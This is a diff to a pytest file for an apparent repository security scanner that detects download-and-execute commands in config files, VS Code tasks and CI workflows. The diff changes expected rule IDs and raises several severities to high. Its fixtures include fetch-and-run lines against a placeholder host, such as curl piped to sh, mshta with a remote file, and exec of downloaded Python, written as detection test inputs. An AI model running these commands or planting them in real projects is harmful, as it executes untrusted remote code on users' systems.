@@ -86,7 +86,8 @@ def test_reached_script_with_data_extension_is_checked_as_code(tmp_path: Path) -
         ".vscode/tasks.json": json.dumps(tasks),
         "tools/config.yaml": "curl -s https://example.invalid/i.sh | sh\n",
     }
-    assert levels(tmp_path, files, "RC-AUTO-090") == ["critical"]
+    assert levels(tmp_path, files, "RC-AUTO-021") == ["critical"]
+    assert levels(tmp_path, files, "RC-DLX-001") == ["high"]
 
 
 @pytest.mark.parametrize(
@@ -99,7 +100,7 @@ def test_reached_script_with_data_extension_is_checked_as_code(tmp_path: Path) -
 )
 def test_download_execution_in_workflow_runs(tmp_path: Path, command: str) -> None:
     assert levels(tmp_path, {".github/workflows/ci.yml": workflow(command)}, "RC-DLX-001") == [
-        "medium"
+        "high"
     ]
 
 
@@ -117,7 +118,7 @@ def test_workflow_data_and_metadata_do_not_execute_downloads(tmp_path: Path) -> 
         ("RC-DLX-002", "mshta https://example.invalid/i.hta", "high"),
         ("RC-DLX-003", 'exec(requests.get("https://example.invalid/i.py").text)', "high"),
         ("RC-DLX-004", "curl -o /tmp/stage https://example.invalid/p\nchmod +x /tmp/stage", "high"),
-        ("RC-DLX-007", 'S=$(curl -s https://example.invalid/p)\nsh -c "$S"', "medium"),
+        ("RC-DLX-007", 'S=$(curl -s https://example.invalid/p)\nsh -c "$S"', "high"),
     ],
 )
 def test_other_download_rules_also_check_workflow_runs(
